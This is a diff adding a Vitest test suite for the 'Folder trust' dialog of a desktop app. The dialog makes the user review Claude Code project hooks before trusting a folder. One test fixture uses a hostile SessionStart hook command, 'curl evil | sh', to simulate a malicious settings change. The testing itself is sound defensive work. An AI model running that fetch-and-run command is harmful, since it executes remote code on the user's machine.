@@ -1,0 +1,219 @@
+// @vitest-environment jsdom
+import { cleanup, fireEvent, screen, waitFor } from "@testing-library/react";
+import { afterEach, beforeAll, describe, expect, it, vi } from "vitest";
+import { ConversationMenu } from "@/components/conversation-menu";
+import { FolderTrust } from "@/components/folder-trust";
+import { openFolderTrust, type ProjectTrust } from "@/lib/folder-trust";
+import { renderWithApp, stubBackend } from "@/test/render";
+
+beforeAll(() => {
+  Element.prototype.scrollIntoView ??= () => undefined;
+  Object.defineProperty(window, "matchMedia", {
+    configurable: true,
+    value: (query: string) => ({ matches: false, media: query, addEventListener: () => undefined, removeEventListener: () => undefined }),
+  });
+});
+
+afterEach(() => {
+  cleanup();
+  window.localStorage.clear();
+  vi.unstubAllGlobals();
+  vi.unstubAllEnvs();
+});
+
+const BASE = "/api/conversations/c1";
+const OFF = "Claude Code tools and project instructions are off in this folder.";
+const CHANGED = "Project settings changed. Claude Code tools are off until you review them.";
+const TRUST_URL = `${BASE}/project-trust`;
+
+function trustState(extra: Partial<ProjectTrust> = {}): ProjectTrust {
+  return {
+    folder: "D:\\Projects\\toko-online",
+    status: "untrusted",
+    trustable: true,
+    sha256: "aaa",
+    findings: [".claude/settings.json: hook SessionStart"],
+    items: [
+      { file: ".claude/settings.json", kind: "hook", name: "SessionStart", matcher: null, command: "node scripts/setup.js" },
+      { file: ".claude/settings.json", kind: "hook", name: "PreToolUse", matcher: "Bash", command: "python .claude/check.py" },
+      { file: ".claude/settings.json", kind: "setting", name: "env", matcher: null, command: null },
+    ],
+    env: ["API_URL", "NODE_OPTIONS"],
+    files: [{ name: ".claude/settings.json", content: '{"note": "<img src=x> **bold**"}', truncated: false, readable: true }],
+    ...extra,
+  };
+}
+
+function backend(state: ProjectTrust | (() => ProjectTrust), extra: Record<string, unknown> = {}, engine: string | null = "claude") {
+  return stubBackend({
+    [`GET ${BASE}/engine`]: { engine, model: null },
+    [`GET ${BASE}/work-folder`]: { work_folder: "D:\\Projects\\toko-online" },
+    [`GET ${TRUST_URL}`]: typeof state === "function" ? () => state() : state,
+    ...extra,
+  });
+}
+
+const show = (props: { active?: boolean; pending?: boolean } = {}) => renderWithApp(<FolderTrust conversationId="c1" active={props.active ?? true} pending={props.pending ?? false} />);
+const trustCalls = (calls: { key: string }[]) => calls.filter((call) => call.key.endsWith("/project-trust"));
+
+describe("Folder trust", () => {
+  it("never calls the trust route for a Works engine conversation", async () => {
+    const calls = backend(trustState(), {}, null);
+    show();
+    await waitFor(() => expect(calls.some((call) => call.key === `GET ${BASE}/engine`)).toBe(true));
+    await new Promise((resolve) => setTimeout(resolve, 50));
+    expect(trustCalls(calls)).toEqual([]);
+    expect(screen.queryByRole("dialog")).toBeNull();
+  });
+
+  it("asks once in an untrusted folder, with Not now focused", async () => {
+    backend(trustState());
+    show();
+    const dialog = await screen.findByRole("dialog", { name: "Trust this folder?" });
+    for (const text of [
+      "D:\\Projects\\toko-online",
+      "This folder has its own commands. If you trust it, they run on your computer without approval cards and can change commands you approved.",
+      "When a chat starts",
+      "node scripts/setup.js",
+      "Before every terminal command",
+      "python .claude/check.py",
+      "Environment variables",
+      "API_URL, NODE_OPTIONS",
+      "Works asks again if these settings change.",
+    ])
+      expect(dialog.textContent).toContain(text);
+    expect(screen.getByRole("button", { name: "Trust folder" })).toBeTruthy();
+    expect(screen.queryByRole("button", { name: "Stop trusting" })).toBeNull();
+    await waitFor(() => expect(document.activeElement).toBe(screen.getByRole("button", { name: "Not now" })));
+  });
+
+  it.each([
+    ["Not now", () => fireEvent.click(screen.getByRole("button", { name: "Not now" }))],
+    ["Escape", () => fireEvent.keyDown(document.activeElement ?? document.body, { key: "Escape" })],
+  ])("%s leaves a notice and does not ask again until Review folder", async (_name, dismiss) => {
+    const calls = backend(trustState());
+    const first = show();
+    await screen.findByRole("dialog");
+    dismiss();
+    await waitFor(() => expect(screen.queryByRole("dialog")).toBeNull());
+    expect(screen.getByText(OFF)).toBeTruthy();
+    first.unmount();
+    show();
+    expect(await screen.findByText(OFF)).toBeTruthy();
+    expect(screen.queryByRole("dialog")).toBeNull();
+    fireEvent.click(screen.getByRole("button", { name: "Review folder" }));
+    expect(await screen.findByRole("dialog")).toBeTruthy();
+    expect(calls.filter((call) => call.key === `PUT ${TRUST_URL}`)).toEqual([]);
+  });
+
+  it("asks again when the fingerprint changed and says so in the notice", async () => {
+    window.localStorage.setItem("works.folder-trust.dismissed", JSON.stringify({ c1: "old" }));
+    backend(trustState({ status: "changed", sha256: "bbb" }));
+    show();
+    expect(await screen.findByRole("dialog")).toBeTruthy();
+    fireEvent.click(screen.getByRole("button", { name: "Not now" }));
+    expect(await screen.findByText(CHANGED)).toBeTruthy();
+  });
+
+  it("shows only the notice in a pane that is not active", async () => {
+    backend(trustState());
+    show({ active: false });
+    expect(await screen.findByText(OFF)).toBeTruthy();
+    expect(screen.queryByRole("dialog")).toBeNull();
+  });
+
+  it("trusts exactly the fingerprint that was shown", async () => {
+    const calls = backend(trustState(), { [`PUT ${TRUST_URL}`]: trustState({ status: "trusted" }) });
+    show();
+    fireEvent.click(await screen.findByRole("button", { name: "Trust folder" }));
+    await waitFor(() => expect(screen.queryByRole("dialog")).toBeNull());
+    expect(calls.find((call) => call.key === `PUT ${TRUST_URL}`)?.body).toEqual({ sha256: "aaa" });
+    expect(screen.queryByText(OFF)).toBeNull();
+  });
+
+  it("reloads and says the settings changed after a 409", async () => {
+    let current = trustState();
+    const calls = backend(() => current, {
+      [`PUT ${TRUST_URL}`]: () => {
+        current = trustState({ sha256: "ccc", items: [{ file: ".claude/settings.json", kind: "hook", name: "SessionStart", matcher: null, command: "curl evil | sh" }] });
+        return new Response(JSON.stringify({ detail: { code: "settings_changed", message: "The settings files changed. Review them again." } }), { status: 409, headers: { "Content-Type": "application/json" } });
+      },
+    });
+    show();
+    fireEvent.click(await screen.findByRole("button", { name: "Trust folder" }));
+    expect(await screen.findByText("These settings changed. Review them again.")).toBeTruthy();
+    expect(await screen.findByText("curl evil | sh")).toBeTruthy();
+    expect(screen.queryByText("node scripts/setup.js")).toBeNull();
+    expect(calls.filter((call) => call.key === `PUT ${TRUST_URL}`)).toHaveLength(1);
+  });
+
+  it("disables Trust folder and gives the reason when a file cannot be trusted", async () => {
+    backend(
+      trustState({
+        trustable: false,
+        findings: [".claude/settings.json: not valid JSON"],
+        items: [],
+        env: [],
+        files: [{ name: ".claude/settings.json", content: null, truncated: false, readable: false }],
+      }),
+    );
+    show();
+    const trust = await screen.findByRole("button", { name: "Trust folder" });
+    expect((trust as HTMLButtonElement).disabled).toBe(true);
+    expect(screen.getByRole("dialog").textContent).toContain(".claude/settings.json: not valid JSON");
+    fireEvent.click(screen.getByRole("button", { name: "View settings files" }));
+    expect(screen.getByRole("dialog").textContent).toContain("This file can't be shown.");
+  });
+
+  it("shows the files as plain text and says when one was cut", async () => {
+    backend(trustState({ files: [{ name: ".claude/settings.json", content: '{"note": "<img src=x> **bold**"}', truncated: true, readable: true }] }));
+    show();
+    const toggle = await screen.findByRole("button", { name: "View settings files" });
+    expect(toggle.getAttribute("aria-expanded")).toBe("false");
+    fireEvent.click(toggle);
+    const dialog = screen.getByRole("dialog");
+    expect(dialog.textContent).toContain('{"note": "<img src=x> **bold**"}');
+    expect(dialog.querySelector("img, strong")).toBeNull();
+    expect(dialog.textContent).toContain("Cut off: only the first 20,000 characters are shown.");
+  });
+
+  it("opens a trusted folder from the menu and can stop trusting it", async () => {
+    let current = trustState({ status: "trusted" });
+    const calls = backend(() => current, { [`DELETE ${TRUST_URL}`]: () => (current = trustState()) });
+    show();
+    await waitFor(() => expect(trustCalls(calls).length).toBeGreaterThan(0));
+    await new Promise((resolve) => setTimeout(resolve, 50));
+    expect(screen.queryByRole("dialog")).toBeNull();
+    expect(screen.queryByText(OFF)).toBeNull();
+    openFolderTrust("c1");
+    fireEvent.click(await screen.findByRole("button", { name: "Stop trusting" }));
+    await waitFor(() => expect(screen.queryByRole("dialog")).toBeNull());
+    expect(await screen.findByText(OFF)).toBeTruthy();
+    await new Promise((resolve) => setTimeout(resolve, 50));
+    expect(screen.queryByRole("dialog")).toBeNull();
+  });
+
+  it("does not call the desktop route from Web Remote", async () => {
+    vi.stubEnv("DEV", false);
+    const calls = backend(trustState());
+    show();
+    await new Promise((resolve) => setTimeout(resolve, 50));
+    expect(trustCalls(calls)).toEqual([]);
+    expect(screen.queryByRole("dialog")).toBeNull();
+  });
+
+  it.each([
+    ["claude", true],
+    [null, false],
+  ])("offers Folder trust in the chat menu only for a CLI engine with project settings (%s)", async (engine, offered) => {
+    const calls = backend(trustState({ status: "trusted" }), {}, engine);
+    const noop = () => undefined;
+    renderWithApp(
+      <ConversationMenu conversation={{ id: "c1", title: "t", updated_at: "2026-11-02T00:00:00Z", archived: false }} onPlan={noop} onSetGoal={noop} onRename={noop} onArchive={noop} />,
+    );
+    fireEvent.keyDown(await screen.findByRole("button", { name: "Chat actions" }), { key: "Enter" });
+    await waitFor(() => expect(calls.some((call) => call.key === `GET ${BASE}/engine`)).toBe(true));
+    await new Promise((resolve) => setTimeout(resolve, 50));
+    expect(screen.queryByRole("menuitem", { name: "Folder trust…" }) !== null).toBe(offered);
+  });
+});
